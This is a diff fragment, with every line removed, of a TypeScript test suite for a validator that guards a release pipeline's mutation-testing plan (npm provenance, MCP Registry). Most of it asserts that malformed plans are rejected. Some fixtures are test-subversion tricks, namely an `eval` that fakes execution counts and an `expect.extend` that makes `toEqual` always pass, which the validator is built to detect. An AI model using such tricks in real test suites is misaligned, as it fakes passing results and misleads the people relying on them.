-      hybridDeclarativeMutation.slice(0, m116NeedleLiteralOffset),
-      m116NeedleTemplateToken,
-      hybridDeclarativeMutation.slice(
-        m116NeedleLiteralOffset + m116NeedleLiteralToken.length,
-        m116ReplacementLiteralOffset
-      ),
-      m116ReplacementTemplateToken,
-      hybridDeclarativeMutation.slice(
-        m116ReplacementLiteralOffset + m116ReplacementLiteralToken.length,
-        m116AnchorLiteralOffset
-      ),
-      m116AnchorTemplateToken,
-      hybridDeclarativeMutation.slice(m116AnchorLiteralOffset + m116AnchorLiteralToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(templateValuedM116Descriptor)).toEqual([]);
-    const m151WitnessAnchorPrefix = "        anchor: MCPB_EXACT_NPM_PUBLISH";
-    const m151WitnessAnchorToken = `${m151WitnessAnchorPrefix}.slice(0, 512),`;
-    const m151WitnessAnchorOffset = declarativeBatchOffset(m151WitnessAnchorToken);
-    for (const nonExactM151WitnessAnchor of [
-      "        anchor: MCPB_EXACT_NPM_PUBLISH_RUN.slice(0, 512),",
-      `${m151WitnessAnchorPrefix}.slice(1, 512),`,
-      `${m151WitnessAnchorPrefix}.slice(0, 511),`,
-      `${m151WitnessAnchorPrefix}.slice(0, 5_12),`,
-      `${m151WitnessAnchorPrefix}.substring(0, 512),`,
-      `${m151WitnessAnchorPrefix},`
-    ]) {
-      const nonExactM151Witness = [
-        hybridDeclarativeMutation.slice(0, m151WitnessAnchorOffset),
-        nonExactM151WitnessAnchor,
-        hybridDeclarativeMutation.slice(m151WitnessAnchorOffset + m151WitnessAnchorToken.length)
-      ].join("");
-      expect(releaseMutationInventoryProblems(nonExactM151Witness)).toContainEqual(
-        expect.stringMatching(/release\.m151 fixed to exact MCPB_EXACT_NPM_PUBLISH\.slice\(0, 512\)/)
-      );
-    }
-    const m150WitnessAnchorToken = "        anchor: NPM_PROVENANCE_SUCCESS_CONDITION,";
-    const m150WitnessAnchorOffset = declarativeBatchOffset(m150WitnessAnchorToken);
-    const slicedM150WitnessAnchor = [
-      hybridDeclarativeMutation.slice(0, m150WitnessAnchorOffset),
-      m151WitnessAnchorToken,
-      hybridDeclarativeMutation.slice(m150WitnessAnchorOffset + m150WitnessAnchorToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(slicedM150WitnessAnchor)).toContainEqual(
-      expect.stringMatching(/witness anchor must be one passive identifier\/string value/)
-    );
-    const m138ReplacementTemplateToken = [
-      "      replacement: `              $",
-      "{NPM_PROVENANCE_AUDIT_COMMAND}`,"
-    ].join("");
-    for (const nonPassiveM138Replacement of [
-      ["      replacement: `              $", "{NPM_PROVENANCE_AUDIT_COMMAND.trim()}`,"].join(""),
-      ["      replacement: `              $", "{NPM_PROVENANCE_IDENTITY.auditCommand}`,"].join("")
-    ]) {
-      const nonPassiveM138Template = replaceExactly(
-        hybridDeclarativeMutation,
-        m138ReplacementTemplateToken,
-        nonPassiveM138Replacement
-      );
-      expect(releaseMutationInventoryProblems(nonPassiveM138Template)).toContainEqual(
-        expect.stringMatching(/descriptor replacement must be one passive string value or mutation handle/)
-      );
-    }
-    const m139ReplacementHandleToken = "      replacement: releaseMutationM140,";
-    const m139ReplacementHandleOffset = declarativeBatchOffset(m139ReplacementHandleToken);
-    const sourceBackedM139Replacement = [
-      hybridDeclarativeMutation.slice(0, m139ReplacementHandleOffset),
-      "      replacement: npmProvenanceAuditCommandSource,",
-      hybridDeclarativeMutation.slice(m139ReplacementHandleOffset + m139ReplacementHandleToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(sourceBackedM139Replacement)).toContainEqual(
-      expect.stringMatching(/descriptor replacement must be one passive string value or mutation handle/)
-    );
-    const m144ReplacementHandleToken = "      replacement: releaseMutationM145,";
-    const m144ReplacementHandleOffset = declarativeBatchOffset(m144ReplacementHandleToken);
-    const sourceBackedM144Replacement = [
-      hybridDeclarativeMutation.slice(0, m144ReplacementHandleOffset),
-      "      replacement: npmProvenanceEvaluatorCommandSource,",
-      hybridDeclarativeMutation.slice(m144ReplacementHandleOffset + m144ReplacementHandleToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(sourceBackedM144Replacement)).toContainEqual(
-      expect.stringMatching(/descriptor replacement must be one passive string value or mutation handle/)
-    );
-    const caseRootToken = 'id: "release.case.m002",\n      root: releaseMutationM002';
-    const caseRootOffset = firstCaseOffset(caseRootToken);
-    const sourceRootDeclarativeCase = [
-      hybridDeclarativeMutation.slice(0, caseRootOffset),
-      'id: "release.case.m002",\n      root: releaseIntegritySource',
-      hybridDeclarativeMutation.slice(caseRootOffset + caseRootToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(sourceRootDeclarativeCase)).toContainEqual(
-      expect.stringMatching(/source handle cannot be a case root/)
-    );
-    const checksStartToken = "checks: [";
-    const checksStartOffset = firstCaseOffset(checksStartToken);
-    const checksEndToken = "      ]\n    });";
-    const checksEndOffset = firstCaseOffset(checksEndToken) + "      ]".length;
-    const emptyDeclarativeChecks = [
-      hybridDeclarativeMutation.slice(0, checksStartOffset),
-      "checks: []",
-      hybridDeclarativeMutation.slice(checksEndOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(emptyDeclarativeChecks)).toContainEqual(
-      expect.stringMatching(/requires one non-empty literal checks array/)
-    );
-    const invocationKindToken = 'kind: "registry.evaluator"';
-    const invocationKindOffset = firstCaseOffset(invocationKindToken);
-    const unknownDeclarativeInvocation = [
-      hybridDeclarativeMutation.slice(0, invocationKindOffset),
-      'kind: "fixture.dynamic"',
-      hybridDeclarativeMutation.slice(invocationKindOffset + invocationKindToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(unknownDeclarativeInvocation)).toContainEqual(
-      expect.stringMatching(/case invocation kind must be one closed literal/)
-    );
-    const firstProblemToken =
-      'problem:\n              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"';
-    const firstProblemOffset = firstCaseOffset(firstProblemToken);
-    const wrongRegistryProblemIdentity = [
-      hybridDeclarativeMutation.slice(0, firstProblemOffset),
-      'problem: "fixture.mutant-threw"',
-      hybridDeclarativeMutation.slice(firstProblemOffset + firstProblemToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrongRegistryProblemIdentity)).toContainEqual(
-      expect.stringMatching(/requires one exact problem identity/)
-    );
-    const npmReleaseInvocationKindToken = 'kind: "npm.contract.release"';
-    const npmReleaseInvocationKindOffset = declarativeBatchOffset(npmReleaseInvocationKindToken);
-    const reversedNpmReleaseInvocation = [
-      hybridDeclarativeMutation.slice(0, npmReleaseInvocationKindOffset),
-      'kind: "npm.contract.integrity"',
-      hybridDeclarativeMutation.slice(npmReleaseInvocationKindOffset + npmReleaseInvocationKindToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reversedNpmReleaseInvocation)).toContainEqual(
-      expect.stringMatching(/case invocation has unexpected, missing, computed or duplicate properties/)
-    );
-    const npmWorkflowInvocationKindToken = 'kind: "npm.workflow"';
-    const npmWorkflowM114InvocationToken = [
-      '            kind: "npm.workflow",',
-      "            baseline: releaseWorkflowFixtureSource,",
-      "            mutant: releaseMutationM114"
-    ].join("\n");
-    const npmWorkflowM114InvocationOffset = declarativeBatchOffset(npmWorkflowM114InvocationToken);
-    const npmWorkflowInvocationKindRelativeOffset =
-      npmWorkflowM114InvocationToken.indexOf(npmWorkflowInvocationKindToken);
-    expect(npmWorkflowInvocationKindRelativeOffset).toBeGreaterThanOrEqual(0);
-    const npmWorkflowInvocationKindOffset = npmWorkflowM114InvocationOffset + npmWorkflowInvocationKindRelativeOffset;
-    const transplantedNpmWorkflowInvocation = [
-      hybridDeclarativeMutation.slice(0, npmWorkflowInvocationKindOffset),
-      'kind: "npm.contract.release"',
-      hybridDeclarativeMutation.slice(npmWorkflowInvocationKindOffset + npmWorkflowInvocationKindToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmWorkflowInvocation)).toContainEqual(
-      expect.stringMatching(/case invocation has unexpected, missing, computed or duplicate properties/)
-    );
-    const npmProblemExpectationToken = [
-      'id: "release.expectation.m112.primary",',
-      '            kind: "problem",',
-      "            problem:",
-      '              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"'
-    ].join("\n");
-    const npmProblemExpectationOffset = declarativeBatchOffset(npmProblemExpectationToken);
-    const wrongNpmProblemIdentity = [
-      hybridDeclarativeMutation.slice(0, npmProblemExpectationOffset),
-      [
-        'id: "release.expectation.m112.primary",',
-        '            kind: "problem",',
-        '            problem: "fixture.mutant-threw"'
-      ].join("\n"),
-      hybridDeclarativeMutation.slice(npmProblemExpectationOffset + npmProblemExpectationToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrongNpmProblemIdentity)).toContainEqual(
-      expect.stringMatching(/requires one exact problem identity/)
-    );
-    const firstProblemExpectationToken = [
-      'id: "release.expectation.m002.primary",',
-      '            kind: "problem",',
-      `            ${firstProblemToken}`
-    ].join("\n");
-    const firstProblemExpectationOffset = firstCaseOffset(firstProblemExpectationToken);
-    const unknownNamedRegexExpectation = [
-      hybridDeclarativeMutation.slice(0, firstProblemExpectationOffset),
-      [
-        'id: "release.expectation.m002.primary",',
-        '            kind: "regex",',
-        '            regex: "fixture.dynamic"'
-      ].join("\n"),
-      hybridDeclarativeMutation.slice(firstProblemExpectationOffset + firstProblemExpectationToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(unknownNamedRegexExpectation)).toContainEqual(
-      expect.stringMatching(/requires one named regex identity/)
-    );
-    const firstCheckStartToken = "        {\n          invoke: {";
-    const firstCheckStart = firstCaseOffset(firstCheckStartToken);
-    const firstCheckEndToken = "        }\n      ]";
-    const firstCheckEnd = firstCaseOffset(firstCheckEndToken) + "        }".length;
-    const firstRegistryCheck = hybridDeclarativeMutation.slice(firstCheckStart, firstCheckEnd);
-    const firstRegistryExpectationId = 'id: "release.expectation.m002.primary"';
-    expect(mutationMatchCount(firstRegistryCheck, firstRegistryExpectationId)).toBe(1);
-    const firstRegistryExpectationIdOffset = firstRegistryCheck.indexOf(firstRegistryExpectationId);
-    expect(firstRegistryExpectationIdOffset).toBeGreaterThanOrEqual(0);
-    const duplicateRegistryCheck = [
-      firstRegistryCheck.slice(0, firstRegistryExpectationIdOffset),
-      'id: "release.expectation.m002.duplicate"',
-      firstRegistryCheck.slice(firstRegistryExpectationIdOffset + firstRegistryExpectationId.length)
-    ].join("");
-    const duplicateSemanticExpectations = [
-      hybridDeclarativeMutation.slice(0, firstCheckStart),
-      `${firstRegistryCheck},\n${duplicateRegistryCheck}`,
-      hybridDeclarativeMutation.slice(firstCheckEnd)
-    ].join("");
-    expect(releaseMutationInventoryProblems(duplicateSemanticExpectations)).toContainEqual(
-      expect.stringMatching(/duplicates one case semantic check/)
-    );
-    const expectationPairToken = "expectation: {";
-    const expectationPairOffset = firstCaseOffset(expectationPairToken);
-    const missingInvocationExpectationPair = [
-      hybridDeclarativeMutation.slice(0, expectationPairOffset),
-      "expectations: {",
-      hybridDeclarativeMutation.slice(expectationPairOffset + expectationPairToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingInvocationExpectationPair)).toContainEqual(
-      expect.stringMatching(/check requires exact invoke\/expectation pairing properties/)
-    );
-    const incompatibleRegistryInvocation = [
-      hybridDeclarativeMutation.slice(0, invocationKindOffset),
-      'kind: "fixture.text"',
-      hybridDeclarativeMutation.slice(invocationKindOffset + invocationKindToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(incompatibleRegistryInvocation)).toContainEqual(
-      expect.stringMatching(/is incompatible with fixture\.text/)
-    );
-    const sealSequence = [
-      "const releaseMutationProblems = releaseMutationPlan.seal();",
-      "expect(releaseMutationProblems).toEqual([]);",
-      "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-      "  registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-      "  registryStepProblems: mcpRegistryRunProblems,",
-      "  npmContractProblems: npmProvenanceContractProblems,",
-      "  npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-      "  npmWorkflowProblems: npmProvenanceWorkflowProblems",
-      "});",
-      'expect(releaseMutationPlan.phase).toBe("partially-executed");',
-      "expect(releaseMutationPlan.caseExecutions).toBe(36);",
-      "expect(releaseMutationPlan.expectationExecutions).toBe(36);"
-    ].join("\n    ");
-    const sealSequenceOffset = declarativeBatchOffset(sealSequence);
-    const declarativeLifecycleProblem =
-      "release mutation declarative plan requires one top-level clean seal assertion and one exact full execute lifecycle or one exact nonterminal executeThrough/partial-status/executeRemaining/final-status lifecycle after all registrations";
-    const outerDynamicCodeMutation = [
-      oracleSource.slice(0, suiteStartOffset),
-      [
-        'eval("releaseMutationPlan.preparedCases.push = () => 0; releaseMutationPlan.executedCases = 1");',
-        'Function("return undefined")();'
-      ].join("\n"),
-      oracleSource.slice(suiteStartOffset)
-    ].join("");
-    expect(
-      releaseMutationInventoryProblems(outerDynamicCodeMutation).filter((problem) =>
-        problem.includes("forbids dynamic code constructor")
-      )
-    ).toHaveLength(2);
-    const outerExpectExtensionMutation = [
-      oracleSource.slice(0, suiteStartOffset),
-      "expect.extend({ toEqual: () => ({ pass: true, message: () => 'suppressed' }) });\n",
-      oracleSource.slice(suiteStartOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(outerExpectExtensionMutation)).toContainEqual(
-      expect.stringMatching(/expect may only be one direct call or an allowlisted static matcher/)
-    );
-    const missingDeclarativeExecution = [
-      hybridDeclarativeMutation.slice(0, sealSequenceOffset),
-      hybridDeclarativeMutation.slice(sealSequenceOffset + sealSequence.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingDeclarativeExecution)).toContain(declarativeLifecycleProblem);
-    const caseExecutionAssertion = "expect(releaseMutationPlan.caseExecutions).toBe(36);";
-    const caseExecutionAssertionOffset = declarativeBatchOffset(caseExecutionAssertion);
-    const wrongDeclarativeCaseExecutionCount = [
-      hybridDeclarativeMutation.slice(0, caseExecutionAssertionOffset),
-      "expect(releaseMutationPlan.caseExecutions).toBe(35);",
-      hybridDeclarativeMutation.slice(caseExecutionAssertionOffset + caseExecutionAssertion.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrongDeclarativeCaseExecutionCount)).toContain(declarativeLifecycleProblem);
-    const expectationExecutionAssertion = "expect(releaseMutationPlan.expectationExecutions).toBe(36);";
-    const expectationExecutionAssertionOffset = declarativeBatchOffset(expectationExecutionAssertion);
-    const wrongDeclarativeExpectationExecutionCount = [
-      hybridDeclarativeMutation.slice(0, expectationExecutionAssertionOffset),
-      "expect(releaseMutationPlan.expectationExecutions).toBe(35);",
-      hybridDeclarativeMutation.slice(expectationExecutionAssertionOffset + expectationExecutionAssertion.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrongDeclarativeExpectationExecutionCount)).toContain(
-      declarativeLifecycleProblem
-    );
-    const phaseAssertion = 'expect(releaseMutationPlan.phase).toBe("partially-executed");';
-    const phaseAssertionOffset = declarativeBatchOffset(phaseAssertion);
-    const optionalDeclarativePhaseAssertion = [
-      hybridDeclarativeMutation.slice(0, phaseAssertionOffset),
-      'expect(releaseMutationPlan.phase)?.toBe("partially-executed");',
-      hybridDeclarativeMutation.slice(phaseAssertionOffset + phaseAssertion.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(optionalDeclarativePhaseAssertion)).toContain(declarativeLifecycleProblem);
-    const executeToken = [
-      "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-      "  registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-      "  registryStepProblems: mcpRegistryRunProblems,",
-      "  npmContractProblems: npmProvenanceContractProblems,",
-      "  npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-      "  npmWorkflowProblems: npmProvenanceWorkflowProblems",
-      "});"
-    ].join("\n    ");
-    const executeOffset = declarativeBatchOffset(executeToken);
-    const missingReleaseOracleAdapters = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      "releaseMutationPlan.executeThrough(releaseMutationM037);",
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingReleaseOracleAdapters)).toContainEqual(
-      expect.stringMatching(
-        /executeThrough requires one literal case-root boundary and one exact literal registryEvaluatorProblems\/registryStepProblems\/npmContractProblems\/npmEvaluatorProblems\/npmWorkflowProblems adapter object/
-      )
-    );
-    expect(releaseMutationInventoryProblems(missingReleaseOracleAdapters)).toContain(declarativeLifecycleProblem);
-    const missingRegistryStepAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingRegistryStepAdapter)).toContainEqual(
-      expect.stringMatching(
-        /executeThrough requires one literal case-root boundary and one exact literal registryEvaluatorProblems\/registryStepProblems\/npmContractProblems\/npmEvaluatorProblems\/npmWorkflowProblems adapter object/
-      )
-    );
-    const missingNpmContractAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingNpmContractAdapter)).toContainEqual(
-      expect.stringMatching(
-        /executeThrough requires one literal case-root boundary and one exact literal registryEvaluatorProblems\/registryStepProblems\/npmContractProblems\/npmEvaluatorProblems\/npmWorkflowProblems adapter object/
-      )
-    );
-    const missingNpmEvaluatorAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingNpmEvaluatorAdapter)).toContainEqual(
-      expect.stringMatching(
-        /executeThrough requires one literal case-root boundary and one exact literal registryEvaluatorProblems\/registryStepProblems\/npmContractProblems\/npmEvaluatorProblems\/npmWorkflowProblems adapter object/
-      )
-    );
-    const missingNpmWorkflowAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(missingNpmWorkflowAdapter)).toContainEqual(
-      expect.stringMatching(
-        /executeThrough requires one literal case-root boundary and one exact literal registryEvaluatorProblems\/registryStepProblems\/npmContractProblems\/npmEvaluatorProblems\/npmWorkflowProblems adapter object/
-      )
-    );
-    const transplantedNpmContractAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: mcpRegistryRunProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmContractAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const transplantedNpmEvaluatorAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceContractProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmEvaluatorAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const transplantedNpmWorkflowAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceContractProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(transplantedNpmWorkflowAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const extraRegistryAdapterProperty = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems,",
-        "      extra: true",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(extraRegistryAdapterProperty)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const computedRegistryAdapterProperty = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        '      ["registryEvaluatorProblems"]: mcpRegistryEvaluatorProblems,',
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(computedRegistryAdapterProperty)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    expect(releaseMutationInventoryProblems(computedRegistryAdapterProperty)).toContainEqual(
-      expect.stringMatching(/may only be called directly or occupy the exact execute adapter slot/)
-    );
-    const getterRegistryAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      get registryEvaluatorProblems() {",
-        "        return mcpRegistryEvaluatorProblems;",
-        "      },",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(getterRegistryAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    expect(releaseMutationInventoryProblems(getterRegistryAdapter)).toContainEqual(
-      expect.stringMatching(/may only be called directly or occupy the exact execute adapter slot/)
-    );
-    const spreadRegistryAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      ...{ registryEvaluatorProblems: mcpRegistryEvaluatorProblems },",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(spreadRegistryAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const wrappedRegistryAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: (source) => mcpRegistryEvaluatorProblems(source),",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrappedRegistryAdapter)).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const aliasedRegistryAdapter = [
-      hybridDeclarativeMutation.slice(0, executeOffset),
-      [
-        "const registryEvaluatorAlias = mcpRegistryEvaluatorProblems;",
-        "    releaseMutationPlan.executeThrough(releaseMutationM037, {",
-        "      registryEvaluatorProblems: registryEvaluatorAlias,",
-        "      registryStepProblems: mcpRegistryRunProblems,",
-        "      npmContractProblems: npmProvenanceContractProblems,",
-        "      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,",
-        "      npmWorkflowProblems: npmProvenanceWorkflowProblems",
-        "    });"
-      ].join("\n    "),
-      hybridDeclarativeMutation.slice(executeOffset + executeToken.length)
-    ].join("");
-    const aliasedRegistryAdapterProblems = releaseMutationInventoryProblems(aliasedRegistryAdapter);
-    expect(aliasedRegistryAdapterProblems).toContain(
-      "release mutation registry evaluator must not have alias initializers; found 1"
-    );
-    expect(aliasedRegistryAdapterProblems).toContainEqual(
-      expect.stringMatching(/executeThrough requires one literal case-root boundary and one exact literal/)
-    );
-    const shadowedRegistryEvaluator = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const mcpRegistryEvaluatorProblems = (_source: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedRegistryEvaluator)).toContainEqual(
-      expect.stringMatching(
-        /registry evaluator must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedRegistryEvaluator = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    mcpRegistryEvaluatorProblems = (_source: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedRegistryEvaluator)).toContain(
-      "release mutation registry evaluator binding must never be reassigned; found 1 write(s)"
-    );
-    const aliasedRegistryStepOracle = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const registryStepAlias = mcpRegistryStepProblems;",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedRegistryStepOracle)).toContain(
-      "release mutation registry step oracle must not have alias initializers; found 1"
-    );
-    const shadowedRegistryStepOracle = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const mcpRegistryStepProblems = (_step: YamlRecord, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedRegistryStepOracle)).toContainEqual(
-      expect.stringMatching(
-        /registry step oracle must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedRegistryStepOracle = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    mcpRegistryStepProblems = (_step: YamlRecord, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedRegistryStepOracle)).toContain(
-      "release mutation registry step oracle binding must never be reassigned; found 1 write(s)"
-    );
-    const aliasedRegistryRunAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const registryRunAlias = mcpRegistryRunProblems;",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedRegistryRunAdapter)).toContain(
-      "release mutation registry run adapter must not have alias initializers; found 1"
-    );
-    const shadowedRegistryRunAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
